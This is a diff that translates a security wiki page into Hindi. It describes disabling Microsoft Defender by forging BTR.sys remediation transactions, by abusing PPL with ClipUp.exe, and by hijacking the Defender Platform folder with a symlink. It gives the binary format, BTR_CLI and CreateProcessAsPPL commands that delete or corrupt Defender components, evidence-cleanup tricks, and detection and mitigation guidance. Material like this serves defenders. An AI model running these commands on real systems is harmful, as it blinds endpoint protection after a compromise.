-## Microsoft Defender `BTR.sys` की trusted-functionality का दुरुपयोग
+## <span class="translation-source-anchor" id="microsoft-defender-btrsys-trusted-functionality-abuse"></span>Microsoft Defender `BTR.sys` की विश्वसनीय कार्यक्षमता का दुरुपयोग
 
-Defender का **Boot-Time Removal** driver, classic BYOVD का एक उपयोगी counterexample है। `BTR.sys` एक वैध Microsoft-signed remediation component है, जिसमें memory-corruption bug नहीं है और न ही IOCTL interface; इसके बजाय, administrator access और `SeLoadDriverPrivilege` हासिल करने के बाद, operator इसका private remediation transaction forge करके इच्छित Ring-0 file/registry operations कर सकता है। यह **post-compromise AV/EDR-neutralization primitive है, initial access या privilege escalation नहीं**, और conspicuous third-party driver import करने के बजाय driver को target के अपने `MpEngine.dll` के `BOOTTIMETOOL` resource से extract किया जा सकता है।<sup>[[36]](#references)</sup>
+Defender का **बूट-टाइम रिमूवल** ड्राइवर, क्लासिक BYOVD का एक उपयोगी प्रतिउदाहरण है। `BTR.sys` Microsoft का एक वैध, हस्ताक्षरित उपचार घटक है, जिसमें मेमोरी करप्शन संबंधी कोई बग नहीं है और न ही कोई IOCTL इंटरफ़ेस है; एडमिनिस्ट्रेटर पहुँच और `SeLoadDriverPrivilege` प्राप्त करने के बाद, ऑपरेटर इसके बजाय इसके निजी उपचार लेनदेन को जाली बना सकता है और इच्छित Ring-0 फ़ाइल/रजिस्ट्री कार्रवाइयाँ कर सकता है। यह **सिस्टम से समझौता होने के बाद AV/EDR को निष्क्रिय करने का एक तरीका है, शुरुआती पहुँच या विशेषाधिकार बढ़ाने का नहीं**, और किसी स्पष्ट रूप से पहचाने जाने वाले तृतीय-पक्ष ड्राइवर को आयात करने के बजाय, ड्राइवर को लक्ष्य की अपनी `MpEngine.dll` के `BOOTTIMETOOL` संसाधन से निकाला जा सकता है।<sup>[[36]](#references)</sup>
 
-### One-shot driver को stage करना
+### <span class="translation-source-anchor" id="staging-the-one-shot-driver"></span>एकबारगी इस्तेमाल वाले ड्राइवर को स्टेज करना
 
-Defender आम तौर पर इस resource को random `[a-z]{8}.sys` फ़ाइल के रूप में drop करता है और इसी तरह नाम वाली kernel service register करता है। `DriverEntry` service की `Args` value पढ़ता है, referenced NTFS ADS खोलता है, action list को decrypt और validate करता है, feedback लिखता है, और सफल execution के बाद `0xC0000056` (`STATUS_DELETE_PENDING`) लौटाता है, ताकि driver resident रहने के बजाय unload हो जाए। Forged service में निम्नलिखित विशिष्ट values होती हैं।<sup>[[36]](#references)[[37]](#references)</sup>
+Defender आम तौर पर संसाधन को एक यादृच्छिक `[a-z]{8}.sys` फ़ाइल के रूप में छोड़ता है और इसी तरह नाम वाली कर्नेल सेवा पंजीकृत करता है। `DriverEntry` सेवा का `Args` मान पढ़ता है, संदर्भित NTFS ADS खोलता है, कार्रवाई सूची को डिक्रिप्ट और मान्य करता है, फ़ीडबैक लिखता है, और सफल निष्पादन के बाद `0xC0000056` (`STATUS_DELETE_PENDING`) लौटाता है, ताकि ड्राइवर रेज़िडेंट बने रहने के बजाय अनलोड हो जाए। जाली सेवा में निम्नलिखित विशिष्ट मान होते हैं।<sup>[[36]](#references)[[37]](#references)</sup>
 
 ```text
 Type         = 1
@@ -1064,24 +1064,24 @@ Group        = Boot Bus Extender
 Args         = C:\Windows\System32\drivers\<random>.sys:changelist
 ```
 
-`:changelist` stream में एक RC4-encrypted blob होता है। विश्लेषित builds एक निश्चित 256-byte key का पुनः उपयोग करते हैं, इसलिए encryption authorization boundary नहीं है। एक मान्य plaintext में 24-byte global header (`Magic=0xFEE1DEAD`, `Version=2`, `PayloadOffset=0x10`, header CRC और payload से निकला transaction ID) होता है, जिसके बाद null-terminated UTF-16 feedback path और कितने भी items होते हैं। हर item में 16-byte header (`DataSize`, `Action`, `HeaderCRC`, `DataCRC`) और action-specific data होता है, जिसके अंत में **ठीक चार NUL bytes** होते हैं। हर header/data region को CRC-32 polynomial `0xEDB88320`, initial state `0xFFFFFFFF`, और **बिना final XOR** (`~CRC32`) से अलग-अलग जाँचा जाता है; हर region के लिए CRC state रीसेट होता है।<sup>[[36]](#references)[[37]](#references)</sup>
+`:changelist` स्ट्रीम में एक RC4-एन्क्रिप्टेड ब्लॉब होता है। विश्लेषित बिल्ड एक निश्चित 256-बाइट कुंजी का पुनः उपयोग करते हैं, इसलिए एन्क्रिप्शन प्राधिकरण की सीमा नहीं है। एक मान्य प्लेनटेक्स्ट में 24-बाइट का वैश्विक हेडर (`Magic=0xFEE1DEAD`, `Version=2`, `PayloadOffset=0x10`, हेडर CRC और पेलोड से निकाली गई लेन-देन ID) होता है, जिसके बाद एक नल-टर्मिनेटेड UTF-16 फ़ीडबैक पथ और कितने भी आइटम होते हैं। हर आइटम में 16-बाइट का हेडर (`DataSize`, `Action`, `HeaderCRC`, `DataCRC`) और कार्रवाई-विशिष्ट डेटा होता है, जिसका अंत **ठीक चार NUL बाइट्स** से होता है। हर हेडर/डेटा क्षेत्र को CRC-32 बहुपद `0xEDB88320`, प्रारंभिक स्थिति `0xFFFFFFFF`, और **कोई फ़ाइनल XOR नहीं** (`~CRC32`) का उपयोग करके स्वतंत्र रूप से जाँचा जाता है; हर क्षेत्र के लिए CRC स्थिति रीसेट की जाती है।<sup>[[36]](#references)[[37]](#references)</sup>
 
-स्वीकार किए गए action IDs इन kernel primitives को उजागर करते हैं।<sup>[[36]](#references)[[37]](#references)</sup>
+स्वीकृत कार्रवाई ID ये कर्नेल प्रिमिटिव उपलब्ध कराती हैं।<sup>[[36]](#references)[[37]](#references)</sup>
 
-| ID | Item data | परिणाम |
+| ID | आइटम डेटा | परिणाम |
 | --- | --- | --- |
-| 1 | `[UTF-16 path]` | किसी फ़ाइल को हटाना, locked file सहित |
-| 2 | `[UTF-16 path]` | खाली directory हटाना |
-| 3 | `[Flags][source][destination]` | फ़ाइल को attacker द्वारा चुने गए protected path पर ले जाना; खाली destination का अर्थ है हटाना |
-| 4 | `[Flags][key path]` | Registry key को recursively हटाना |
-| 5 | `[Flags][key path + "\\" + value]` | Registry value हटाना |
-| 6 | `[Flags][type][size][key path + "\\" + value][data]` | Registry value बनाना/अपडेट करना और अनुपस्थित key paths बनाना |
+| 1 | `[UTF-16 path]` | किसी फ़ाइल को हटाएँ, लॉक की गई फ़ाइल सहित |
+| 2 | `[UTF-16 path]` | खाली डायरेक्टरी हटाएँ |
+| 3 | `[Flags][source][destination]` | फ़ाइल को हमलावर द्वारा चुने गए संरक्षित पथ पर ले जाएँ; खाली गंतव्य का अर्थ है हटाना |
+| 4 | `[Flags][key path]` | रजिस्ट्री कुंजी को रिकर्सिव ढंग से हटाएँ |
+| 5 | `[Flags][key path + "\\" + value]` | रजिस्ट्री मान हटाएँ |
+| 6 | `[Flags][type][size][key path + "\\" + value][data]` | रजिस्ट्री मान बनाएँ/अपडेट करें और अनुपस्थित कुंजी पथ बनाएँ |
 
-Actions 5 और 6 के लिए, wire पर key/value separator में **लगातार दो backslashes** होते हैं; सामान्य तरीके से format किया गया path सही तरह से split नहीं होगा। Feedback file अधिकतर request को ही दर्शाती है, लेकिन हर item के पहले चार data bytes उसके resulting `NTSTATUS` बन जाते हैं। Actions 1 और 2 में, जिनमें leading flags field नहीं होता, BTR path को चार reserved trailing bytes में खिसका देता है ताकि उस status के लिए जगह बन सके।<sup>[[36]](#references)</sup>
+कार्रवाई 5 और 6 के लिए, वायर पर कुंजी/मान विभाजक **लगातार दो बैकस्लैश** हैं; पारंपरिक रूप से फ़ॉर्मैट किया गया पथ सही ढंग से विभाजित नहीं होगा। फ़ीडबैक फ़ाइल ज़्यादातर अनुरोध की प्रतिलिपि होती है, लेकिन हर आइटम के पहले चार डेटा बाइट उसके परिणामी `NTSTATUS` बन जाते हैं। कार्रवाई 1 और 2 के लिए, जिनमें शुरुआत में फ़्लैग फ़ील्ड नहीं होता, BTR स्थिति के लिए जगह बनाने हेतु पथ को चार आरक्षित अंतिम बाइटों में खिसका देता है।<sup>[[36]](#references)</sup>
 
-### `BTR_CLI` workflow और शुरुआती boot window
+### <span class="translation-source-anchor" id="btr_cli-workflow-and-early-boot-window"></span>`BTR_CLI` कार्यप्रवाह और शुरुआती-बूट अवधि
 
-[`BTR_CLI`](https://github.com/Dump-GUY/BTR_CLI) पूरी chain लागू करता है: local Defender से `BTR.sys` निकालना, `<random>.sys:changelist` और एक feedback stream बनाना, chained actions को serialize/checksum/encrypt करना, सीधे service registry key बनाना, फिर `-trigger now` के लिए `NtLoadDriver` call करना या `-trigger boot` के लिए इसे system-start driver के रूप में छोड़ देना। सीधे registry staging करने से सामान्य SCM `CreateServiceW` path बच जाता है और इसलिए service-install Event ID 7045 उत्पन्न **नहीं** होता। Boot-triggered artifacts को बाद में `BTR_CLI.exe -cleanup <service_name>` से हटाया जा सकता है।<sup>[[36]](#references)[[37]](#references)</sup>
+[`BTR_CLI`](https://github.com/Dump-GUY/BTR_CLI) पूरी प्रक्रिया लागू करता है: स्थानीय Defender से `BTR.sys` निकालना, `<random>.sys:changelist` और फ़ीडबैक स्ट्रीम बनाना, चेन की गई कार्रवाइयों को क्रमबद्ध/चेकसम/एन्क्रिप्ट करना, सेवा रजिस्ट्री कुंजी सीधे बनाना, फिर `NtLoadDriver` को `-trigger now` के लिए कॉल करना या उसे `-trigger boot` के लिए सिस्टम-स्टार्ट ड्राइवर के रूप में छोड़ देना। सीधे रजिस्ट्री में स्टेजिंग करने से सामान्य SCM `CreateServiceW` पथ बच जाता है और इसलिए सेवा-इंस्टॉलेशन Event ID 7045 **उत्पन्न नहीं** होता। बूट-ट्रिगर किए गए आर्टिफ़ैक्ट बाद में `BTR_CLI.exe -cleanup <service_name>`.<sup>[[36]](#references)[[37]](#references)</sup> से हटाए जा सकते हैं
 
 ```powershell
 # Runtime: remove protected security-service registrations from Ring 0
@@ -1091,39 +1091,39 @@ BTR_CLI.exe -chain -item "4|HKLM\SYSTEM\CurrentControlSet\Services\WdFilter" -it
 BTR_CLI.exe -a 1 -s "C:\Windows\System32\drivers\wd\WdFilter.sys" -trigger boot
 ```
 
-`Start=0` उपयोगी नहीं है, क्योंकि storage stack और `SystemRoot` link तैयार होने से पहले BTR, `DriverEntry` से file I/O करता है। `Start=1` और high-priority `Boot Bus Extender` group के साथ यह Phase 1 में execute होता है: NTFS उपयोग के लिए तैयार होता है, लेकिन कई system-start security drivers और user-mode EDR services initialize नहीं हुए होते। `WdFilter` जैसे boot-start filters पहले से load हो सकते हैं, फिर भी BTR अगले start से पहले उनकी binaries या service configuration हटा सकता है और SCM द्वारा launch किए जाने से पहले service executables delete कर सकता है। ELAM इस gap को बंद नहीं करता, क्योंकि BTR boot-start evaluation के बाद चलता है और उसके पास valid Microsoft signature होता है।<sup>[[36]](#references)</sup>
+`Start=0` उपयोग योग्य नहीं है, क्योंकि स्टोरेज स्टैक और `SystemRoot` लिंक तैयार होने से पहले BTR, `DriverEntry` से फ़ाइल I/O करता है। इसके बजाय `Start=1` और उच्च-प्राथमिकता वाला `Boot Bus Extender` समूह Phase 1 में चलता है: NTFS उपयोग योग्य है, लेकिन सिस्टम-स्टार्ट के कई सुरक्षा ड्राइवर और यूज़र-मोड EDR सेवाएँ अभी आरंभ नहीं हुई हैं। `WdFilter` जैसे बूट-स्टार्ट फ़िल्टर पहले से लोड हो सकते हैं, फिर भी BTR अगली शुरुआत से पहले उनकी बाइनरी या सेवा कॉन्फ़िगरेशन हटा सकता है और SCM द्वारा लॉन्च किए जाने से पहले सेवा निष्पादनयोग्य फ़ाइलें मिटा सकता है। ELAM इस कमी को दूर नहीं करता, क्योंकि BTR बूट-स्टार्ट मूल्यांकन के बाद चलता है और उसके पास एक मान्य Microsoft हस्ताक्षर होता है।<sup>[[36]](#references)</sup>
 
-एक transaction में कई actions execute होते हैं। PoC, hard-coded `\SystemRoot\Temp\BootClean.log` के लिए Action 1 को सबसे आगे जोड़ता है: BTR यह log बनाता है, फिर अपने delete request को पूरा करके unload होने से पहले इसे हटा देता है। इससे evidence कम होता है; वहीं feedback को `<random>.sys:<random>.dat` में रखने से driver और दोनों streams को एक साथ हटाया जा सकता है।<sup>[[36]](#references)[[37]](#references)</sup>
+एक ही ट्रांज़ैक्शन में कई कार्रवाइयाँ निष्पादित होती हैं। PoC हार्ड-कोड किए गए `\SystemRoot\Temp\BootClean.log` के लिए Action 1 को सबसे पहले जोड़ता है: BTR यह लॉग बनाता है, फिर अपने ही डिलीट अनुरोध को पूरा करके अनलोड होने से पहले उसे हटा देता है। इससे सबूत कम हो जाते हैं, जबकि `<random>.sys:<random>.dat` में फ़ीडबैक रखने से ड्राइवर और दोनों स्ट्रीम एक साथ हटाए जा सकते हैं।<sup>[[36]](#references)[[37]](#references)</sup>
 
-### High-signal detection correlations
+### <span class="translation-source-anchor" id="high-signal-detection-correlations"></span>उच्च-सिग्नल पहचान सहसंबंध
 
-केवल signature पर आधारित rules और Microsoft vulnerable-driver blocklist, BTR की intended functionality के दुरुपयोग को संबोधित नहीं करते। इन behavioral correlations को प्राथमिकता दें और साथ ही legitimate Defender lineage को किसी arbitrary launcher से अलग पहचानें।<sup>[[36]](#references)</sup>
+केवल हस्ताक्षर पर आधारित नियम और Microsoft की असुरक्षित-ड्राइवर ब्लॉकलिस्ट, BTR की इच्छित कार्यक्षमता के दुरुपयोग को संबोधित नहीं करते। इन व्यवहारगत सहसंबंधों को प्राथमिकता दें, और Defender की वैध वंशावली को किसी मनमाने लॉन्चर से अलग पहचानें।<sup>[[36]](#references)</sup>
 
-- **Sysmon 15:** `.sys:changelist` का बनना BTR staging में हमेशा होता है। उसी `.sys` से जुड़ा `.dat` ADS खास तौर पर संदिग्ध है, क्योंकि legitimate Defender आम तौर पर feedback को `C:\ProgramData\Microsoft\Windows Defender\Scans\RebootActions\` के अंतर्गत रखता है।
-- **System 7045 के बिना Sysmon 12/13:** `HKLM\SYSTEM\CurrentControlSet\Services\<random>` के direct creation को correlate करें, जिसमें `Args=...:changelist` और `Group=Boot Bus Extender` हों, लेकिन कोई matching SCM installation event न हो।
-- **Sysmon 6 -> 23:** किसी non-Defender lineage से ज्ञात BTR driver load को उसके बाद `System`/PID 4 द्वारा की गई file deletion से correlate करें—खासकर security binaries के मामले में।
-- **Sysmon 11 -> 23:** `System`/PID 4 द्वारा `\SystemRoot\Temp\BootClean.log` को तेज़ी से बनाने और हटाने पर alert करें।
-- `SeLoadDriverPrivilege` के assignment/enabling को सीमित करें और audit करें; जब `cmd.exe`, PowerShell या किसी unknown process द्वारा security-tool driver stage किया गया हो, तो केवल Microsoft signature पर्याप्त भरोसे की वजह नहीं है।
+- **Sysmon 15:** `.sys:changelist` का बनना BTR स्टेजिंग में सार्वभौमिक है। उसी `.sys` से जुड़ा `.dat` ADS विशेष रूप से संदिग्ध है, क्योंकि वैध Defender आम तौर पर फ़ीडबैक को `C:\ProgramData\Microsoft\Windows Defender\Scans\RebootActions\` के नीचे रखता है।
+- **System 7045 के बिना Sysmon 12/13:** `HKLM\SYSTEM\CurrentControlSet\Services\<random>` का प्रत्यक्ष निर्माण, जिसमें `Args=...:changelist` और `Group=Boot Bus Extender` हों, उससे संबंधित करें जिसमें SCM का कोई मिलान करता इंस्टॉलेशन इवेंट न हो।
+- **Sysmon 6 -> 23:** गैर-Defender वंशावली से ज्ञात BTR ड्राइवर लोड होने के बाद `System`/PID 4 के नाम से की गई फ़ाइल हटाने की कार्रवाई से सहसंबंध करें, विशेषकर सुरक्षा बाइनरी के लिए।
+- **Sysmon 11 -> 23:** `System`/PID 4 द्वारा `\SystemRoot\Temp\BootClean.log` को तेज़ी से बनाने और हटाने पर अलर्ट दें।
+- `SeLoadDriverPrivilege` के आवंटन/सक्रियण को सीमित करें और उसका ऑडिट करें; जब `cmd.exe`, PowerShell या कोई अज्ञात प्रक्रिया सुरक्षा-टूल ड्राइवर को स्टेज करे, तो केवल Microsoft हस्ताक्षर पर्याप्त भरोसा नहीं देता।
 
-## LOLBINs के साथ AV/EDR से छेड़छाड़ करने के लिए Protected Process Light (PPL) का दुरुपयोग
+## <span class="translation-source-anchor" id="abusing-protected-process-light-ppl-to-tamper-avedr-with-lolbins"></span>LOLBINs से AV/EDR के साथ छेड़छाड़ करने के लिए Protected Process Light (PPL) का दुरुपयोग
 
-Protected Process Light (PPL) signer/level hierarchy लागू करता है, ताकि केवल समान या उच्चतर protected processes ही एक-दूसरे से छेड़छाड़ कर सकें। Offensive दृष्टिकोण से, अगर आप वैध रूप से PPL-enabled binary launch कर सकते हैं और उसके arguments नियंत्रित कर सकते हैं, तो benign functionality (जैसे logging) को AV/EDR द्वारा उपयोग की जाने वाली protected directories के विरुद्ध constrained, PPL-backed write primitive में बदल सकते हैं।<sup>[[16]](#references)[[17]](#references)[[18]](#references)[[19]](#references)[[20]](#references)</sup>
+Protected Process Light (PPL) हस्ताक्षरकर्ता/स्तर की पदानुक्रम लागू करता है, ताकि केवल समान या उच्चतर सुरक्षा वाले प्रोसेस ही एक-दूसरे के साथ छेड़छाड़ कर सकें। आक्रामक दृष्टिकोण से, यदि आप वैध रूप से PPL-सक्षम बाइनरी लॉन्च कर सकते हैं और उसके आर्ग्युमेंट नियंत्रित कर सकते हैं, तो आप सौम्य कार्यक्षमता (जैसे, लॉगिंग) को एक सीमित, AV/EDR द्वारा उपयोग की जाने वाली संरक्षित डायरेक्टरियों के विरुद्ध PPL-समर्थित लेखन प्रिमिटिव में बदल सकते हैं।<sup>[[16]](#references)[[17]](#references)[[18]](#references)[[19]](#references)[[20]](#references)</sup>
 
-किसी process को PPL के रूप में चलाने के लिए
-- Target EXE (और कोई भी loaded DLL) को PPL-capable EKU के साथ signed होना चाहिए।
-- Process को इन flags के साथ CreateProcess का उपयोग करके बनाया जाना चाहिए: `EXTENDED_STARTUPINFO_PRESENT | CREATE_PROTECTED_PROCESS`।
-- ऐसा compatible protection level request किया जाना चाहिए जो binary के signer से मेल खाता हो (जैसे anti-malware signers के लिए `PROTECTION_LEVEL_ANTIMALWARE_LIGHT`, Windows signers के लिए `PROTECTION_LEVEL_WINDOWS`)। गलत levels पर creation विफल हो जाएगा।
+किसी प्रोसेस को PPL के रूप में चलाने के लिए क्या आवश्यक है
+- लक्ष्य EXE (और लोड की गई सभी DLL) पर PPL-सक्षम EKU के साथ हस्ताक्षर होना चाहिए।
+- प्रोसेस को इन फ़्लैग्स के साथ CreateProcess का उपयोग करके बनाया जाना चाहिए: `EXTENDED_STARTUPINFO_PRESENT | CREATE_PROTECTED_PROCESS`.
+- बाइनरी के हस्ताक्षरकर्ता से मेल खाने वाला संगत सुरक्षा स्तर अनुरोधित होना चाहिए (जैसे, एंटी-मैलवेयर हस्ताक्षरकर्ताओं के लिए `PROTECTION_LEVEL_ANTIMALWARE_LIGHT`, Windows हस्ताक्षरकर्ताओं के लिए `PROTECTION_LEVEL_WINDOWS`)। गलत स्तर होने पर प्रोसेस बनाना विफल होगा।
 
-PP/PPL और LSASS protection के व्यापक परिचय के लिए यह भी देखें:
+PP/PPL और LSASS सुरक्षा का व्यापक परिचय यहाँ भी देखें:
 
 {{#ref}}
 stealing-credentials/credentials-protections.md
 {{#endref}}
 
-Launcher tooling
-- Open-source helper: CreateProcessAsPPL (protection level चुनता है और target EXE को arguments forward करता है):
+लॉन्चर टूलिंग
+- ओपन-सोर्स सहायक: CreateProcessAsPPL (सुरक्षा स्तर चुनता है और लक्ष्य EXE को आर्ग्युमेंट आगे भेजता है):
   - [https://github.com/2x7EQ13/CreateProcessAsPPL](https://github.com/2x7EQ13/CreateProcessAsPPL)<sup>[[19]](#references)</sup>
-- उपयोग का पैटर्न:
+- उपयोग का तरीका:
 
 ```text
 CreateProcessAsPPL.exe <level 0..4> <path-to-ppl-capable-exe> [args...]
@@ -1133,111 +1133,111 @@ CreateProcessAsPPL.exe 1 C:\Windows\System32\ClipUp.exe <args>
 CreateProcessAsPPL.exe 3 <anti-malware-signed-exe> <args>
 ```
 
-LOLBIN primitive: ClipUp.exe
+LOLBIN प्रिमिटिव: ClipUp.exe
 - हस्ताक्षरित सिस्टम बाइनरी `C:\Windows\System32\ClipUp.exe` स्वयं को लॉन्च करती है और कॉलर द्वारा निर्दिष्ट पथ पर लॉग फ़ाइल लिखने के लिए एक पैरामीटर स्वीकार करती है।
-- PPL process के रूप में लॉन्च किए जाने पर, फ़ाइल लेखन PPL backing के साथ होता है।
-- ClipUp उन पथों को parse नहीं कर सकता जिनमें spaces हों; सामान्यतः सुरक्षित स्थानों तक पहुँचने के लिए 8.3 short paths का उपयोग करें।
+- PPL प्रक्रिया के रूप में लॉन्च होने पर, फ़ाइल लेखन PPL के समर्थन से होता है।
+- ClipUp रिक्त स्थान वाले पथों को पार्स नहीं कर सकता; आम तौर पर सुरक्षित स्थानों तक पहुँचने के लिए 8.3 छोटे पथों का उपयोग करें।
 
-8.3 short path helpers
-- Short names की सूची बनाएँ: प्रत्येक parent directory में `dir /x` चलाएँ।
-- cmd में short path निकालें: `for %A in ("C:\ProgramData\Microsoft\Windows Defender\Platform") do @echo %~sA`
+8.3 छोटे पथों के सहायक
+- छोटे नामों की सूची बनाएँ: प्रत्येक पैरेंट डायरेक्टरी में `dir /x`।
+- cmd में छोटा पथ निकालें: `for %A in ("C:\ProgramData\Microsoft\Windows Defender\Platform") do @echo %~sA`
 
-Abuse chain (abstract)
-1) एक launcher (जैसे, CreateProcessAsPPL) का उपयोग करके `CREATE_PROTECTED_PROCESS` के साथ PPL-capable LOLBIN (ClipUp) लॉन्च करें।
-2) किसी सुरक्षित AV directory (जैसे, Defender Platform) में फ़ाइल बनवाने के लिए ClipUp का log-path argument दें। ज़रूरत पड़ने पर 8.3 short names का उपयोग करें।
-3) यदि AV के चलते समय target binary सामान्यतः खुली/locked रहती है (जैसे, MsMpEng.exe), तो AV शुरू होने से पहले boot पर write शेड्यूल करें; इसके लिए ऐसी auto-start service इंस्टॉल करें जो भरोसेमंद रूप से पहले चलती हो। Process Monitor (boot logging) से boot ordering की पुष्टि करें।
-4) Reboot पर, PPL-backed write AV द्वारा अपनी binaries को lock करने से पहले होती है, जिससे target file corrupt हो जाती है और AV शुरू नहीं हो पाता।
+दुरुपयोग की कड़ी (सारांश)
+1) लॉन्चर (जैसे, CreateProcessAsPPL) का उपयोग करके PPL-सक्षम LOLBIN (ClipUp) को `CREATE_PROTECTED_PROCESS` के साथ लॉन्च करें।
+2) ClipUp को लॉग-पथ आर्ग्युमेंट दें, ताकि किसी सुरक्षित AV डायरेक्टरी (जैसे, Defender Platform) में फ़ाइल बनाई जा सके। ज़रूरत पड़ने पर 8.3 छोटे नामों का उपयोग करें।
+3) यदि लक्ष्य बाइनरी चलते समय AV द्वारा सामान्यतः खुली/लॉक रहती है (जैसे, MsMpEng.exe), तो एक ऑटो-स्टार्ट सेवा इंस्टॉल करके लेखन को बूट के समय, AV के शुरू होने से पहले निर्धारित करें, जो भरोसेमंद ढंग से पहले चलती हो। Process Monitor (बूट लॉगिंग) से बूट क्रम की पुष्टि करें।
+4) रीबूट पर, PPL-समर्थित लेखन AV द्वारा अपनी बाइनरी लॉक करने से पहले होता है, जिससे लक्ष्य फ़ाइल दूषित हो जाती है और स्टार्टअप रुक जाता है।
 
-Example invocation (safety के लिए paths redacted/shortened):
+उदाहरण इनवोकेशन (सुरक्षा के लिए पथों को छिपाया/छोटा किया गया है):
 
 ```text
 # Run ClipUp as PPL at Windows signer level (1) and point its log to a protected folder using 8.3 names
 CreateProcessAsPPL.exe 1 C:\Windows\System32\ClipUp.exe -ppl C:\PROGRA~3\MICROS~1\WINDOW~1\Platform\<ver>\samplew.dll
 ```
 
-नोट्स और सीमाएँ
-- आप ClipUp द्वारा लिखे जाने वाले कंटेंट को नियंत्रित नहीं कर सकते; केवल उसकी जगह नियंत्रित कर सकते हैं। यह primitive सटीक कंटेंट injection के बजाय corruption के लिए उपयुक्त है।
-- सेवा install/start करने और reboot window के लिए local admin/SYSTEM की आवश्यकता है।
-- Timing महत्वपूर्ण है: target खुला नहीं होना चाहिए; boot-time execution से file locks से बचा जा सकता है।
+टिप्पणियाँ और सीमाएँ
+- आप यह नियंत्रित नहीं कर सकते कि ClipUp क्या लिखता है—सिर्फ़ उसका स्थान तय कर सकते हैं; यह तरीका सटीक सामग्री डालने के बजाय फ़ाइल को दूषित करने के लिए उपयुक्त है।
+- सेवा इंस्टॉल/शुरू करने के लिए स्थानीय एडमिन/SYSTEM अधिकार और रीबूट का अवसर आवश्यक है।
+- समय बहुत महत्वपूर्ण है: लक्ष्य फ़ाइल खुली नहीं होनी चाहिए; बूट-समय निष्पादन फ़ाइल लॉक से बचाता है।
 
 पहचान
-- Boot के आसपास असामान्य arguments के साथ `ClipUp.exe` का process creation, खासकर जब उसका parent कोई non-standard launcher हो।
-- Auto-start के लिए कॉन्फ़िगर की गई नई services, जो संदिग्ध binaries चलाती हों और लगातार Defender/AV से पहले शुरू होती हों। Defender startup failures से पहले service creation/modification की जाँच करें।
-- Defender binaries/Platform directories की file integrity monitoring; protected-process flags वाले processes द्वारा अनपेक्षित file creations/modifications।
-- ETW/EDR telemetry: `CREATE_PROTECTED_PROCESS` के साथ बनाए गए processes और non-AV binaries द्वारा असामान्य PPL level उपयोग पर ध्यान दें।
+- बूट के आसपास असामान्य आर्ग्युमेंट के साथ `ClipUp.exe` की प्रक्रिया बनना, खासकर जब पैरेंट गैर-मानक लॉन्चर हों।
+- ऐसी नई सेवाएँ जो संदिग्ध बाइनरी को ऑटो-स्टार्ट के लिए कॉन्फ़िगर करती हैं और लगातार Defender/AV से पहले शुरू होती हैं। Defender स्टार्टअप विफलताओं से पहले सेवा बनाने/बदलने की जाँच करें।
+- Defender बाइनरी/Platform डायरेक्टरी पर फ़ाइल अखंडता निगरानी रखें; सुरक्षित-प्रक्रिया फ़्लैग वाले प्रोसेस द्वारा अप्रत्याशित फ़ाइल निर्माण/संशोधन पर ध्यान दें।
+- ETW/EDR टेलीमेट्री: `CREATE_PROTECTED_PROCESS` के साथ बनाई गई प्रक्रियाओं और गैर-AV बाइनरी द्वारा PPL स्तर के असामान्य उपयोग पर नज़र रखें।
 
-Mitigations
-- WDAC/Code Integrity: सीमित करें कि कौन-सी signed binaries PPL के रूप में चल सकती हैं और किन parents के अंतर्गत; वैध contexts के बाहर ClipUp invocation को block करें।
-- Service hygiene: auto-start services के creation/modification को सीमित करें और start-order manipulation की निगरानी करें।
-- सुनिश्चित करें कि Defender tamper protection और early-launch protections सक्षम हों; binary corruption के संकेत देने वाली startup errors की जाँच करें।
-- यदि आपके environment के अनुकूल हो, तो security tooling रखने वाले volumes पर 8.3 short-name generation बंद करने पर विचार करें (अच्छी तरह test करें)।
+निवारण
+- WDAC/Code Integrity: सीमित करें कि कौन-सी हस्ताक्षरित बाइनरी PPL के रूप में चल सकती हैं और किन पैरेंट प्रक्रियाओं के अंतर्गत; वैध संदर्भों के बाहर ClipUp के निष्पादन को रोकें।
+- सेवा स्वच्छता: ऑटो-स्टार्ट सेवाओं के निर्माण/संशोधन को सीमित करें और स्टार्ट-ऑर्डर में हेरफेर की निगरानी करें।
+- सुनिश्चित करें कि Defender की छेड़छाड़-सुरक्षा और अर्ली-लॉन्च सुरक्षा सक्षम हों; बाइनरी के दूषित होने का संकेत देने वाली स्टार्टअप त्रुटियों की जाँच करें।
+- यदि आपके परिवेश के अनुकूल हो, तो सुरक्षा टूलिंग वाले वॉल्यूम पर 8.3 शॉर्ट-नेम जनरेशन बंद करने पर विचार करें (अच्छी तरह परीक्षण करें)।
 
-## Platform Version Folder Symlink Hijack के ज़रिए Microsoft Defender के साथ छेड़छाड़
+## <span class="translation-source-anchor" id="tampering-microsoft-defender-via-platform-version-folder-symlink-hijack"></span>प्लैटफ़ॉर्म वर्ज़न फ़ोल्डर सिमलिंक हाइजैक के ज़रिए Microsoft Defender से छेड़छाड़
 
-Windows Defender यह तय करता है कि उसे किस platform से चलना है, इसके लिए वह इन सबफ़ोल्डरों को enumerate करता है:
+Windows Defender यह चुनता है कि वह नीचे दिए गए स्थान के सबफ़ोल्डरों की गणना करके किस प्लैटफ़ॉर्म से चलेगा:
 - `C:\ProgramData\Microsoft\Windows Defender\Platform\`
 
-यह सबसे ऊँची lexicographic version string वाला सबफ़ोल्डर चुनता है (जैसे, `4.18.25070.5-0`), फिर वहाँ से Defender service processes शुरू करता है (और service/registry paths को उसी अनुसार update करता है)। यह चयन directory reparse points (symlinks) समेत directory entries पर भरोसा करता है। एक administrator इसका लाभ उठाकर Defender को attacker-writable path पर redirect कर सकता है और DLL sideloading या service disruption कर सकता है।<sup>[[21]](#references)[[22]](#references)</sup>
+यह सबसे ऊँची लेक्सिकोग्राफ़िक वर्ज़न स्ट्रिंग वाला सबफ़ोल्डर चुनता है (जैसे, `4.18.25070.5-0`), फिर वहीं से Defender की सेवा प्रक्रियाएँ शुरू करता है (सेवा/रजिस्ट्री पथ उसी के अनुसार अपडेट करता है)। इस चयन में डायरेक्टरी रीपार्स पॉइंट (सिमलिंक) समेत डायरेक्टरी प्रविष्टियों पर भरोसा किया जाता है। एक प्रशासक इसका लाभ उठाकर Defender को हमलावर के लिखने योग्य पथ पर रीडायरेक्ट कर सकता है और DLL साइडलोडिंग या सेवा में व्यवधान पैदा कर सकता है।<sup>[[21]](#references)[[22]](#references)</sup>
 
 पूर्वापेक्षाएँ
-- Local Administrator (Platform folder के अंतर्गत directories/symlinks बनाने के लिए आवश्यक)
-- Reboot करने या Defender platform re-selection trigger करने की क्षमता (boot पर service restart)
-- केवल built-in tools आवश्यक हैं (`mklink`)
+- स्थानीय प्रशासक (Platform फ़ोल्डर में डायरेक्टरी/सिमलिंक बनाने के लिए आवश्यक)
